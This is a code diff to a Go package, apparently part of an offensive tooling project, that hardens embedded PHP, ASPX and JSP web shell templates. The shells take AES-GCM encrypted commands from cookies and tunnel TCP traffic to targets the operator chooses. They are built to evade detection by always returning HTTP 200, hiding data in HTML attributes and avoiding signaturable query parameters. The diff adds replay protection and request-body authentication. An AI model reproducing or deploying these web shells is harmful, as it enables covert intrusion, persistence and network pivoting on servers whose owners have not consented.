@@ -5,6 +5,8 @@ package webshell
 // Key differences from basic templates:
 //   - AES-256-GCM encryption (not XOR)
 //   - Commands read from cookies (not query params)
+//   - Server-bound client sequences reject replayed commands
+//   - Command authentication covers the exact HTTP request body
 //   - Responses wrapped in HTML with data in data-cfg attribute
 //   - Always returns HTTP 200 OK
 //   - No signaturable ?cmd=, ?sid=, ?target= patterns
@@ -25,21 +27,63 @@ function aesEnc($pt, $k) {
     return $iv . $ct . $tag;
 }
 
-function aesDec($raw, $k) {
+function aesDec($raw, $k, $aad = '') {
     if (strlen($raw) < 28) return false;
     $iv = substr($raw, 0, 12);
     $tag = substr($raw, -16);
     $ct = substr($raw, 12, -16);
-    $pt = openssl_decrypt($ct, 'aes-256-gcm', $k, OPENSSL_RAW_DATA, $iv, $tag);
+    $pt = openssl_decrypt($ct, 'aes-256-gcm', $k, OPENSSL_RAW_DATA, $iv, $tag, $aad);
     return $pt;
 }
 
-function decCmd($cv, $k) {
+function decCmd($cv, $k, $body) {
     $raw = base64_decode(strtr($cv, '-_', '+/'));
     if ($raw === false) return false;
-    $json = aesDec($raw, $k);
+    $json = aesDec($raw, $k, $body);
     if ($json === false) return false;
     return json_decode($json, true);
+}
+
+function serverID($sd) {
+    $path = $sd . DIRECTORY_SEPARATOR . '.server';
+    $f = @fopen($path, 'c+');
+    if (!$f || !@flock($f, LOCK_EX)) return false;
+    rewind($f);
+    $id = trim(stream_get_contents($f));
+    if ($id === '') {
+        $id = bin2hex(random_bytes(16));
+        ftruncate($f, 0); rewind($f); fwrite($f, $id); fflush($f);
+    }
+    flock($f, LOCK_UN); fclose($f);
+    return $id;
+}
+
+function acceptCmd($cmd, $serverID, $sd) {
+    if (!isset($cmd['c'], $cmd['i'], $cmd['q'])) return false;
+    $cid = (string)$cmd['c'];
+    $seq = (int)$cmd['q'];
+    if ($cid === '' || strlen($cid) > 128 || $seq <= 0 || !hash_equals($serverID, (string)$cmd['i'])) return false;
+
+    $path = $sd . DIRECTORY_SEPARATOR . '.rp' . hash('sha256', $cid);
+    $f = @fopen($path, 'c+');
+    if (!$f || !@flock($f, LOCK_EX)) return false;
+    rewind($f);
+    $state = json_decode(stream_get_contents($f), true);
+    $max = is_array($state) && isset($state['m']) ? (int)$state['m'] : 0;
+    $seen = is_array($state) && isset($state['s']) && is_array($state['s']) ? $state['s'] : array();
+    $seqKey = (string)$seq;
+
+    if ($max > 0 && ($seq <= $max - 64 || in_array($seqKey, $seen, true))) {
+        flock($f, LOCK_UN); fclose($f);
+        return false;
+    }
+    if ($seq > $max) $max = $seq;
+    $seen[] = $seqKey;
+    $floor = $max - 63;
+    $seen = array_values(array_filter($seen, function($v) use ($floor) { return (int)$v >= $floor; }));
+    ftruncate($f, 0); rewind($f); fwrite($f, json_encode(array('m' => $max, 's' => $seen))); fflush($f);
+    flock($f, LOCK_UN); fclose($f);
+    return true;
 }
 
 function wrapResp($data, $status, $k) {
@@ -65,16 +109,27 @@ if (!isset($_COOKIE[$CN])) {
     exit;
 }
 
-$cmd = decCmd($_COOKIE[$CN], $EK);
+$sd = sys_get_temp_dir() . DIRECTORY_SEPARATOR . '.bt' . substr(bin2hex($EK), 0, 8);
+if (!is_dir($sd)) @mkdir($sd, 0700, true);
+$serverID = serverID($sd);
+$body = file_get_contents('php://input');
+$cmd = decCmd($_COOKIE[$CN], $EK, $body);
 if ($cmd === false || !isset($cmd['a'])) {
     echo emptyPage();
     exit;
 }
 
-$sd = sys_get_temp_dir() . DIRECTORY_SEPARATOR . '.bt' . substr(bin2hex($EK), 0, 8);
-if (!is_dir($sd)) @mkdir($sd, 0700, true);
+$action = (int)$cmd['a'];
+if ($serverID !== false && $action === 0 && !empty($cmd['c']) && empty($cmd['i']) && empty($cmd['q']) && $body === '') {
+    echo wrapResp(json_encode(array('i' => $serverID)), 0, $EK);
+    exit;
+}
+if ($serverID === false || !acceptCmd($cmd, $serverID, $sd)) {
+    echo emptyPage();
+    exit;
+}
 
-switch ((int)$cmd['a']) {
+switch ($action) {
 case 1: // connect
     $tgt = isset($cmd['t']) ? $cmd['t'] : '';
     if (!$tgt) { echo wrapResp('missing target', 1, $EK); exit; }
@@ -103,7 +158,6 @@ case 2: // send
     $s = @pfsockopen(substr($tgt, 0, $p), (int)substr($tgt, $p + 1), $en, $es, 5);
     if (!$s) { echo wrapResp('connection lost', 1, $EK); exit; }
     stream_set_blocking($s, true);
-    $body = file_get_contents('php://input');
     $raw = base64_decode($body, true);
     if ($raw !== false) {
         $data = aesDec($raw, $EK);
@@ -164,12 +218,20 @@ const aspxSecureTemplate = `<%@ Page Language="C#" AutoEventWireup="true" Valida
 <%@ Import Namespace="System.Text" %>
 <%@ Import Namespace="System.Security.Cryptography" %>
 <%@ Import Namespace="System.Collections" %>
+<%@ Import Namespace="System.Collections.Generic" %>
 <%@ Import Namespace="System.Web.Script.Serialization" %>
 <script runat="server">
     static readonly byte[] _ek = Hd("__ENC_KEY_HEX__");
     static readonly string _cn = "__COOKIE_NAME__";
+    static readonly string _serverId = NewId();
     static Hashtable _ss;
+    static Hashtable _rp;
     static readonly object _lk = new object();
+
+    sealed class ReplayWindow {
+        public ulong Max;
+        public ulong Seen;
+    }
 
     static byte[] Hd(string h) {
         byte[] b = new byte[h.Length / 2];
@@ -188,6 +250,52 @@ const aspxSecureTemplate = `<%@ Page Language="C#" AutoEventWireup="true" Valida
         return _ss;
     }
 
+    static Hashtable Replays() {
+        if (_rp == null) {
+            lock (_lk) {
+                if (_rp == null)
+                    _rp = new Hashtable();
+            }
+        }
+        return _rp;
+    }
+
+    static string NewId() {
+        byte[] id = new byte[16];
+        using (var rng = new RNGCryptoServiceProvider()) rng.GetBytes(id);
+        return BitConverter.ToString(id).Replace("-", "").ToLowerInvariant();
+    }
+
+    static bool AcceptCmd(Dictionary<string,object> cmd) {
+        if (!cmd.ContainsKey("c") || !cmd.ContainsKey("i") || !cmd.ContainsKey("q")) return false;
+        string cid = cmd["c"].ToString();
+        string serverId = cmd["i"].ToString();
+        ulong sequence = Convert.ToUInt64(cmd["q"]);
+        if (cid.Length == 0 || cid.Length > 128 || sequence == 0 || serverId != _serverId) return false;
+
+        lock (_lk) {
+            Hashtable replays = Replays();
+            ReplayWindow window = replays[cid] as ReplayWindow;
+            if (window == null) {
+                if (replays.Count >= 4096) return false;
+                replays[cid] = new ReplayWindow { Max = sequence, Seen = 1 };
+                return true;
+            }
+            if (sequence > window.Max) {
+                ulong advance = sequence - window.Max;
+                window.Seen = advance >= 64 ? 1UL : (window.Seen << (int)advance) | 1UL;
+                window.Max = sequence;
+                return true;
+            }
+            ulong age = window.Max - sequence;
+            if (age >= 64) return false;
+            ulong mask = 1UL << (int)age;
+            if ((window.Seen & mask) != 0) return false;
+            window.Seen |= mask;
+            return true;
+        }
+    }
+
     static byte[] AesEnc(byte[] pt) {
         using (var aes = new AesGcm(_ek)) {
             byte[] iv = new byte[12];
@@ -203,7 +311,7 @@ const aspxSecureTemplate = `<%@ Page Language="C#" AutoEventWireup="true" Valida
         }
     }
 
-    static byte[] AesDec(byte[] raw) {
+    static byte[] AesDec(byte[] raw, byte[] aad) {
         if (raw.Length < 28) return null;
         byte[] iv = new byte[12];
         Array.Copy(raw, 0, iv, 0, 12);
@@ -213,7 +321,10 @@ const aspxSecureTemplate = `<%@ Page Language="C#" AutoEventWireup="true" Valida
         Array.Copy(raw, 12, ct, 0, ct.Length);
         byte[] pt = new byte[ct.Length];
         using (var aes = new AesGcm(_ek)) {
-            aes.Decrypt(iv, ct, tag, pt);
+            if (aad != null && aad.Length > 0)
+                aes.Decrypt(iv, ct, tag, pt, aad);
+            else
+                aes.Decrypt(iv, ct, tag, pt);
         }
         return pt;
     }
@@ -253,8 +364,14 @@ const aspxSecureTemplate = `<%@ Page Language="C#" AutoEventWireup="true" Valida
             cmdRaw = Convert.FromBase64String(b64);
         } catch { Response.Write(EmptyPage()); return; }
 
+        byte[] requestBody;
+        using (var bodyStream = new MemoryStream()) {
+            Request.InputStream.CopyTo(bodyStream);
+            requestBody = bodyStream.ToArray();
+        }
+
         byte[] cmdJson = null;
-        try { cmdJson = AesDec(cmdRaw); } catch { Response.Write(EmptyPage()); return; }
+        try { cmdJson = AesDec(cmdRaw, requestBody); } catch { Response.Write(EmptyPage()); return; }
         if (cmdJson == null) { Response.Write(EmptyPage()); return; }
 
         var js = new JavaScriptSerializer();
@@ -262,6 +379,14 @@ const aspxSecureTemplate = `<%@ Page Language="C#" AutoEventWireup="true" Valida
         if (cmd == null || !cmd.ContainsKey("a")) { Response.Write(EmptyPage()); return; }
 
         int action = Convert.ToInt32(cmd["a"]);
+
+        if (action == 0 && cmd.ContainsKey("c") && !cmd.ContainsKey("i") && !cmd.ContainsKey("q") && requestBody.Length == 0) {
+            Response.Write(WrapResp(Encoding.UTF8.GetBytes("{\"i\":\"" + _serverId + "\"}"), 0));
+            return;
+        }
+        try {
+            if (!AcceptCmd(cmd)) { Response.Write(EmptyPage()); return; }
+        } catch { Response.Write(EmptyPage()); return; }
 
         switch (action) {
         case 1: // connect
@@ -285,12 +410,11 @@ const aspxSecureTemplate = `<%@ Page Language="C#" AutoEventWireup="true" Valida
             string ssid = cmd.ContainsKey("s") ? cmd["s"].ToString() : "";
             TcpClient sc = Sessions()[ssid] as TcpClient;
             if (sc == null) { Response.Write(WrapResp(Encoding.UTF8.GetBytes("session not found"), 1)); return; }
-            string sbody;
-            using (StreamReader sr = new StreamReader(Request.InputStream, Encoding.ASCII)) sbody = sr.ReadToEnd();
+            string sbody = Encoding.ASCII.GetString(requestBody);
             byte[] sdata = null;
             try {
                 byte[] sraw = Convert.FromBase64String(sbody);
-                sdata = AesDec(sraw);
+                sdata = AesDec(sraw, null);
             } catch {
                 Response.Write(WrapResp(Encoding.UTF8.GetBytes("decode failed"), 1));
                 return;
@@ -345,6 +469,19 @@ const aspxSecureTemplate = `<%@ Page Language="C#" AutoEventWireup="true" Valida
 const jspSecureTemplate = `<%@ page import="java.net.*,java.io.*,java.util.*,java.util.concurrent.*,java.security.*,javax.crypto.*,javax.crypto.spec.*" contentType="text/html;charset=UTF-8" %><%!
     static final String EKH = "__ENC_KEY_HEX__";
     static final String CN = "__COOKIE_NAME__";
+    static final String SERVER_ID = newId();
+
+    static class ReplayWindow {
+        long max;
+        long seen;
+        ReplayWindow(long sequence) { max = sequence; seen = 1L; }
+    }
+
+    static String newId() {
+        byte[] id = new byte[16];
+        new SecureRandom().nextBytes(id);
+        return hexEnc(id);
+    }
 
     static byte[] hexDec(String h) {
         int l = h.length();
@@ -372,7 +509,7 @@ const jspSecureTemplate = `<%@ page import="java.net.*,java.io.*,java.util.*,jav
         return out;
     }
 
-    static byte[] aesDec(byte[] raw, byte[] k) throws Exception {
+    static byte[] aesDec(byte[] raw, byte[] k, byte[] aad) throws Exception {
         if (raw.length < 28) return null;
         byte[] iv = new byte[12];
         System.arraycopy(raw, 0, iv, 0, 12);
@@ -380,6 +517,7 @@ const jspSecureTemplate = `<%@ page import="java.net.*,java.io.*,java.util.*,jav
         System.arraycopy(raw, 12, ct, 0, ct.length);
         Cipher c = Cipher.getInstance("AES/GCM/NoPadding");
         c.init(Cipher.DECRYPT_MODE, new SecretKeySpec(k, "AES"), new GCMParameterSpec(128, iv));
+        if (aad != null && aad.length > 0) c.updateAAD(aad);
         return c.doFinal(ct);
     }
 
@@ -410,6 +548,69 @@ const jspSecureTemplate = `<%@ page import="java.net.*,java.io.*,java.util.*,jav
         }
         return s;
     }
+
+    @SuppressWarnings("unchecked")
+    static ConcurrentHashMap<String, ReplayWindow> getReplays(ServletContext ctx) {
+        ConcurrentHashMap<String, ReplayWindow> r = (ConcurrentHashMap<String, ReplayWindow>) ctx.getAttribute("_br");
+        if (r == null) {
+            synchronized (ctx) {
+                r = (ConcurrentHashMap<String, ReplayWindow>) ctx.getAttribute("_br");
+                if (r == null) {
+                    r = new ConcurrentHashMap<String, ReplayWindow>();
+                    ctx.setAttribute("_br", r);
+                }
+            }
+        }
+        return r;
+    }
+
+    static String jsonString(String json, String name) {
+        String marker = "\"" + name + "\":\"";
+        int start = json.indexOf(marker);
+        if (start < 0) return "";
+        start += marker.length();
+        int end = json.indexOf('"', start);
+        return end < 0 ? "" : json.substring(start, end);
+    }
+
+    static long jsonLong(String json, String name) {
+        String marker = "\"" + name + "\":";
+        int start = json.indexOf(marker);
+        if (start < 0) return 0;
+        start += marker.length();
+        int end = start;
+        while (end < json.length() && Character.isDigit(json.charAt(end))) end++;
+        if (end == start) return 0;
+        try { return Long.parseLong(json.substring(start, end)); }
+        catch (Exception ex) { return 0; }
+    }
+
+    static boolean acceptCmd(String clientId, String serverId, long sequence,
+                             ConcurrentHashMap<String, ReplayWindow> replays) {
+        if (clientId.length() == 0 || clientId.length() > 128 || sequence <= 0 || !SERVER_ID.equals(serverId)) return false;
+        ReplayWindow window = replays.get(clientId);
+        if (window == null) {
+            if (replays.size() >= 4096) return false;
+            ReplayWindow fresh = new ReplayWindow(sequence);
+            ReplayWindow existing = replays.putIfAbsent(clientId, fresh);
+            if (existing == null) return true;
+            window = existing;
+        }
+        synchronized (window) {
+            if (sequence > window.max) {
+                long advance = sequence - window.max;
+                window.seen = advance >= 64 ? 1L : (window.seen << (int)advance) | 1L;
+                window.max = sequence;
+                return true;
+            }
+            long age = window.max - sequence;
+            if (age >= 64) return false;
+            long mask = 1L << (int)age;
+            if ((window.seen & mask) != 0) return false;
+            window.seen |= mask;
+            return true;
+        }
+    }
 %><%
     byte[] EK = hexDec(EKH);
 
@@ -439,8 +640,15 @@ const jspSecureTemplate = `<%@ page import="java.net.*,java.io.*,java.util.*,jav
         cmdRaw = java.util.Base64.getDecoder().decode(b64);
     } catch (Exception ex) { out.print(emptyPage()); return; }
 
+    ByteArrayOutputStream bodyOut = new ByteArrayOutputStream();
+    InputStream bodyIn = request.getInputStream();
+    byte[] bodyBuf = new byte[8192];
+    int bodyRead;
+    while ((bodyRead = bodyIn.read(bodyBuf)) != -1) bodyOut.write(bodyBuf, 0, bodyRead);
+    byte[] requestBody = bodyOut.toByteArray();
+
     byte[] cmdJson;
-    try { cmdJson = aesDec(cmdRaw, EK); }
+    try { cmdJson = aesDec(cmdRaw, EK, requestBody); }
     catch (Exception ex) { out.print(emptyPage()); return; }
     if (cmdJson == null) { out.print(emptyPage()); return; }
 
@@ -449,6 +657,17 @@ const jspSecureTemplate = `<%@ page import="java.net.*,java.io.*,java.util.*,jav
     int aIdx = js.indexOf("\"a\":");
     if (aIdx < 0) { out.print(emptyPage()); return; }
     int action = Character.getNumericValue(js.charAt(aIdx + 4));
+
+    String clientId = jsonString(js, "c");
+    String serverId = jsonString(js, "i");
+    long sequence = jsonLong(js, "q");
+    if (action == 0 && clientId.length() > 0 && serverId.length() == 0 && sequence == 0 && requestBody.length == 0) {
+        out.print(wrapResp(("{\"i\":\"" + SERVER_ID + "\"}").getBytes("UTF-8"), (byte)0, EK));
+        return;
+    }
+
+    ConcurrentHashMap<String, ReplayWindow> replays = getReplays(application);
+    if (!acceptCmd(clientId, serverId, sequence, replays)) { out.print(emptyPage()); return; }
 
     ConcurrentHashMap<String, Socket> sessions = getSessions(application);
 
@@ -477,13 +696,9 @@ const jspSecureTemplate = `<%@ page import="java.net.*,java.io.*,java.util.*,jav
         String sid = js.substring(sIdx + 5, sEnd);
         Socket sock = sessions.get(sid);
         if (sock == null) { out.print(wrapResp("session not found".getBytes("UTF-8"), (byte)1, EK)); return; }
-        StringBuilder body = new StringBuilder();
-        BufferedReader reader = request.getReader();
-        char[] cbuf = new char[8192];
-        int n;
-        while ((n = reader.read(cbuf)) != -1) body.append(cbuf, 0, n);
-        byte[] raw = java.util.Base64.getDecoder().decode(body.toString());
-        byte[] data = aesDec(raw, EK);
+        String body = new String(requestBody, "US-ASCII");
+        byte[] raw = java.util.Base64.getDecoder().decode(body);
+        byte[] data = aesDec(raw, EK, null);
         if (data != null) {
             try { OutputStream os = sock.getOutputStream(); os.write(data); os.flush(); }
             catch (Exception ex) { sessions.remove(sid); try { sock.close(); } catch (Exception e2) {} }
